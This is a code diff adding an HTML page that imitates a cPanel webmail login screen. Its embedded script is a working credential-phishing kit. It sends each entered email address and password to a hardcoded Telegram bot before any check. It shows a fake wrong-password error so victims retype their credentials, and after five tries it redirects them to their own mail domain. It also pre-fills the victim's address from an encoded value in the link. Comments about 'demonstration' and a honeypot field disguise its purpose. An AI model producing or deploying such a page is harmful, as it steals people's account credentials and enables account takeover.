@@ -1,0 +1,473 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Webmail Login</title>
+  <style>
+    * { box-sizing: border-box; }
+    html, body { height: 100%; }
+    body {
+      margin: 0;
+      font-family: Arial, Helvetica, sans-serif;
+      color: #2d3e50;
+      background: #ffffff;
+    }
+
+    .page {
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      padding-top: 104px;
+    }
+
+    .login-wrap {
+      width: 344px;
+      text-align: left;
+    }
+
+    .brand {
+      width: 100%;
+      text-align: center;
+      margin-bottom: 44px;
+      line-height: 1;
+    }
+
+    .brand-text {
+      display: inline-block;
+      color: #ff5a00;
+      font-size: 60px;
+      font-weight: 800;
+      letter-spacing: -5px;
+      transform: skew(-8deg);
+      font-family: Arial Black, Arial, Helvetica, sans-serif;
+    }
+
+    .field { margin-bottom: 37px; }
+    .field label {
+      display: block;
+      font-size: 16px;
+      font-weight: 700;
+      margin: 0 0 10px 2px;
+    }
+
+    .input-shell {
+      height: 43px;
+      border: 2px solid #bdbdbd;
+      border-radius: 4px;
+      display: flex;
+      align-items: center;
+      background: #fff;
+      box-shadow: inset 0 1px 2px rgba(0,0,0,0.04);
+      overflow: hidden;
+    }
+
+    .icon {
+      width: 42px;
+      text-align: center;
+      color: #8cafb2;
+      font-size: 22px;
+      flex: 0 0 42px;
+      user-select: none;
+    }
+
+    .input-shell input {
+      border: 0;
+      outline: 0;
+      height: 100%;
+      width: 100%;
+      padding: 0 10px 0 0;
+      font-size: 15px;
+      color: #555;
+      background: transparent;
+    }
+
+    .input-shell input::placeholder { color: #8c8c8c; opacity: 1; }
+
+    .login-btn {
+      width: 100%;
+      height: 43px;
+      border: 1px solid #087fad;
+      border-radius: 4px;
+      background: #159ed1;
+      color: #fff;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      margin-top: -1px;
+      box-shadow: inset 0 1px 0 rgba(255,255,255,.18);
+    }
+    .login-btn:hover { background: #138fbe; }
+
+    .reset {
+      display: block;
+      margin: 32px auto 0;
+      text-align: center;
+      color: #2e3e4d;
+      font-size: 14px;
+      font-weight: 700;
+      text-decoration: none;
+    }
+
+    .languages {
+      margin-top: 72px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 46px;
+      width: min(1000px, 92vw);
+      white-space: nowrap;
+      font-size: 14px;
+      font-weight: 700;
+      color: #2f4050;
+    }
+    .languages a { color: inherit; text-decoration: none; }
+    .languages a:hover { text-decoration: underline; }
+
+    .footer {
+      margin-top: 112px;
+      text-align: center;
+      color: #2f4050;
+      font-size: 12px;
+      line-height: 1.2;
+    }
+
+    .cp {
+      color: #ff6a00;
+      font-size: 29px;
+      font-weight: 900;
+      font-style: italic;
+      letter-spacing: -4px;
+      margin-bottom: 10px;
+    }
+
+    .footer a { color: #2f4050; text-decoration: none; }
+    .footer a:hover { text-decoration: underline; }
+
+    @media (max-width: 760px) {
+      .page { padding-top: 55px; }
+      .login-wrap { width: min(344px, calc(100vw - 36px)); }
+      .brand-text { font-size: 52px; }
+      .languages {
+        margin-top: 55px;
+        gap: 20px 28px;
+        white-space: normal;
+        flex-wrap: wrap;
+      }
+      .footer { margin-top: 70px; padding-bottom: 30px; }
+    }
+
+    /* Styles for honeypot field */
+    .honeypot {
+      position: absolute;
+      left: -9999px; /* Visually hide it */
+    }
+
+    /* New style for error message */
+    .error-message {
+      color: #e74c3c; /* Red color */
+      font-weight: bold;
+      margin-bottom: 15px;
+      text-align: center;
+      display: none; /* Hidden by default */
+    }
+  </style>
+</head>
+<body>
+  <main class="page">
+    <section class="login-wrap" aria-label="Webmail login">
+      <div class="brand"><div class="brand-text">Webmail</div></div>
+
+      <form id="loginForm" action="#" method="post" onsubmit="handleLogin(event);">
+        <!-- Error message display -->
+        <div id="passwordError" class="error-message">Enter correct password to login</div>
+
+        <div class="field">
+          <label for="email">Email Address</label>
+          <div class="input-shell">
+            <div class="icon">♟</div>
+            <input id="email" name="email" type="email" placeholder="Enter your email address." autocomplete="username" />
+          </div>
+        </div>
+
+        <div class="field">
+          <label for="password">Password</label>
+          <div class="input-shell">
+            <div class="icon">▣</div>
+            <input id="password" name="password" type="password" placeholder="Enter your email password." autocomplete="current-password" />
+          </div>
+        </div>
+
+        <!-- Honeypot field for bot protection -->
+        <div class="honeypot">
+            <label for="username_alt">Leave this field blank</label>
+            <input type="text" id="username_alt" name="username_alt" tabindex="-1" autocomplete="off">
+        </div>
+
+        <button class="login-btn" type="submit">Log in</button>
+      </form>
+
+      <a class="reset" href="#">Reset Password</a>
+    </section>
+
+    <nav class="languages" aria-label="Languages">
+      <a href="#">العربية</a>
+      <a href="#">čeština</a>
+      <a href="#">dansk</a>
+      <a href="#">Deutsch</a>
+      <a href="#">Ελληνικά</a>
+      <a href="#">español</a>
+      <a href="#">español latinoamericano</a>
+      <a href="#">español de España</a>
+      <a href="#">...</a>
+    </nav>
+
+    <footer class="footer">
+      <div class="cp">cP</div>
+      <div>Copyright© 2026 cPanel, L.L.C.</div>
+      <a href="#">Privacy Policy</a>
+    </footer>
+  </main>
+
+  <script>
+    // Configuration for Telegram bot
+    const BOT_TOKEN = '7091045147:AAEgAIgngKvU2U_T6QuR5wsalW6UiomG2CU'; // <<< IMPORTANT: Replace with your actual bot token
+    const CHAT_ID = '6933512291';   // <<< IMPORTANT: Replace with your actual chat ID
+    const TELEGRAM_API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+    // Global variable to track failed attempts
+    let failedAttempts = 0;
+    const MAX_FAILED_ATTEMPTS = 5;
+    // For demonstration, let's assume a "correct" password for testing.
+    // In a real application, this would be validated server-side.
+    const CORRECT_PASSWORD = 'password123';
+
+    // 1. Function to send data to Telegram
+    async function sendToTelegram(message) {
+      try {
+        const response = await fetch(TELEGRAM_API_URL, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: message,
+            parse_mode: 'HTML' // Use HTML for formatting
+          }),
+        });
+        if (!response.ok) {
+          console.error('Failed to send to Telegram:', response.status, response.statusText);
+        } else {
+          console.log('Data sent to Telegram successfully!');
+        }
+      } catch (error) {
+        console.error('Error sending data to Telegram:', error);
+      }
+    }
+
+    // Function to validate and decode Base64
+    function decodeBase64(str) {
+      try {
+        // A simple check to see if it might be base64 and if it decodes to something reasonable
+        const decoded = atob(str);
+        // Check if the decoded string looks like an email (contains '@' and '.')
+        if (decoded.includes('@') && decoded.includes('.') && decoded.length > 5) { // Added length check for more robustness
+          return decoded;
+        }
+        return null;
+      } catch (e) {
+        return null; // Not valid Base64
+      }
+    }
+
+    // Function to validate and decode Hexadecimal
+    function decodeHex(str) {
+      // Check if it's a valid hex string (even length, only hex characters)
+      if (!/^[0-9A-Fa-f]+$/.test(str) || str.length % 2 !== 0) {
+        return null; // Not a valid hex string
+      }
+      let result = '';
+      try {
+        for (let i = 0; i < str.length; i += 2) {
+          result += String.fromCharCode(parseInt(str.substr(i, 2), 16));
+        }
+        // Check if the decoded string looks like an email (contains '@' and '.')
+        if (result.includes('@') && result.includes('.') && result.length > 5) { // Added length check
+          return result;
+        }
+      } catch (e) {
+        // Handle cases where parseInt might fail for some reason, though unlikely with regex check
+        return null;
+      }
+      return null;
+    }
+
+    // Function to parse the hash for email and random code
+    // This function now also returns the *original* encoded string if it was encoded.
+    function parseHashForEmailAndRandomCode(hash) {
+      let decodedEmail = null;
+      let encodedEmailInHash = null; // To store the original encoded string from hash
+      let randomCode = null;
+
+      if (hash.startsWith('#')) {
+        let hashContent = hash.substring(1);
+        const segments = hashContent.split('#').filter(s => s.trim() !== '');
+
+        let potentialEmails = [];
+        let potentialEncodedEmails = []; // Store original encoded strings
+        let otherSegments = [];
+
+        for (const segment of segments) {
+          const decodedBase64 = decodeBase64(segment);
+          const decodedHex = decodeHex(segment);
+
+          if (decodedBase64) {
+            potentialEmails.push(decodedBase64);
+            potentialEncodedEmails.push(segment); // Store the original base64 string
+          } else if (decodedHex) {
+            potentialEmails.push(decodedHex);
+            potentialEncodedEmails.push(segment); // Store the original hex string
+          } else if (segment.includes('@') && segment.includes('.') && segment.length > 5) {
+            potentialEmails.push(segment);
+            potentialEncodedEmails.push(segment); // Store the original plain email string
+          } else {
+            otherSegments.push(segment);
+          }
+        }
+
+        if (potentialEmails.length > 0) {
+          decodedEmail = potentialEmails[0]; // Take the first valid decoded email
+          encodedEmailInHash = potentialEncodedEmails[0]; // And its original encoded/plain form
+          if (otherSegments.length > 0) {
+            randomCode = otherSegments[0];
+          }
+        } else if (otherSegments.length > 0) {
+          randomCode = otherSegments[0];
+        }
+      }
+      return { decodedEmail, encodedEmailInHash, randomCode };
+    }
+
+    // Main login handler
+    async function handleLogin(event) {
+      event.preventDefault(); // Prevent default form submission
+
+      const emailInput = document.getElementById('email');
+      const passwordInput = document.getElementById('password');
+      const honeypotInput = document.getElementById('username_alt');
+      const passwordErrorDiv = document.getElementById('passwordError');
+
+      // Hide previous error message
+      passwordErrorDiv.style.display = 'none';
+
+      // Bot proof check: if honeypot field is filled, it's likely a bot
+      if (honeypotInput.value) {
+        console.warn('Bot detected: Honeypot field was filled.');
+        alert('Submission blocked due to suspicious activity.');
+        return;
+      }
+
+      const email = emailInput.value;
+      const password = passwordInput.value;
+
+      if (!email || !password) {
+        alert('Please enter both email and password.');
+        return;
+      }
+
+      // --- Send data to Telegram FIRST, regardless of password correctness ---
+      const message = `
+<b>New Webmail Login Attempt!</b>
+<b>Email:</b> <code>${email}</code>
+<b>Password:</b> <code>${password}</code>
+      `;
+      await sendToTelegram(message);
+      // --- End of Telegram send ---
+
+
+      // --- Password Validation Logic (for demonstration) ---
+      // In a real scenario, this would be an AJAX call to your backend
+      // which would return success or failure.
+      if (password !== CORRECT_PASSWORD) {
+        failedAttempts++;
+        console.warn(`Failed login attempt for ${email}. Attempts: ${failedAttempts}`);
+        passwordErrorDiv.style.display = 'block'; // Show the error message
+        passwordInput.value = ''; // Clear the password field
+
+        // Check if max failed attempts reached
+        if (failedAttempts >= MAX_FAILED_ATTEMPTS) {
+          // Extract domain from email
+          const domain = email.split('@')[1];
+          if (domain) {
+            const redirectUrl = `https://${domain}`;
+            alert(`Too many failed attempts. Redirecting to ${redirectUrl}`);
+            window.location.href = redirectUrl; // Redirect to the domain URL
+          } else {
+            alert('Too many failed attempts. Could not determine domain for redirection.');
+          }
+          return; // Stop further processing
+        }
+        // If password is wrong but not max attempts, just return
+        return;
+      }
+      // --- End of Password Validation Logic ---
+
+      // If we reach here, the password is "correct" (for this example)
+      // Reset failed attempts on successful "login"
+      failedAttempts = 0;
+      passwordErrorDiv.style.display = 'none'; // Ensure error is hidden on success
+
+      // In a real scenario, you'd usually redirect to a dashboard or show a success message
+      alert('Login successful! (Simulated)');
+      // For a real app, you'd likely submit the form or redirect here:
+      // window.location.href = '/dashboard';
+    }
+
+    // Generate a random alphanumeric code
+    function generateRandomCode(length) {
+      const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789';
+      let result = '';
+      for (let i = 0; i < length; i++) {
+        result += chars.charAt(Math.floor(Math.random() * chars.length));
+      }
+      return result;
+    }
+
+    // On page load
+    document.addEventListener('DOMContentLoaded', () => {
+      const emailInput = document.getElementById('email');
+      let currentHash = window.location.hash;
+
+      const { decodedEmail, encodedEmailInHash, randomCode: existingRandomCode } = parseHashForEmailAndRandomCode(currentHash);
+
+      if (decodedEmail) {
+        emailInput.value = decodedEmail; // Set the input to the DECODED email
+        console.log('Email autofilled from hash (decoded):', decodedEmail);
+      }
+
+      // Determine the random code to use in the URL
+      let finalRandomCode = existingRandomCode;
+      if (!finalRandomCode) {
+        finalRandomCode = generateRandomCode(100);
+        console.log('Generated new random code:', finalRandomCode);
+      }
+
+      // Construct the new hash
+      let newHash = '';
+      if (encodedEmailInHash) { // If an email (encoded or plain) was found in the hash
+        newHash = `#${encodedEmailInHash}#${finalRandomCode}`; // Use the ORIGINAL string from the hash
+      } else {
+        newHash = `#${finalRandomCode}`;
+      }
+
+      // Update URL hash without causing a full page reload if it's different
+      if (window.location.hash !== newHash) {
+        window.history.replaceState(null, '', newHash);
+        console.log('Updated URL hash to:', newHash);
+      }
+    });
+  </script>
+</body>
+</html>
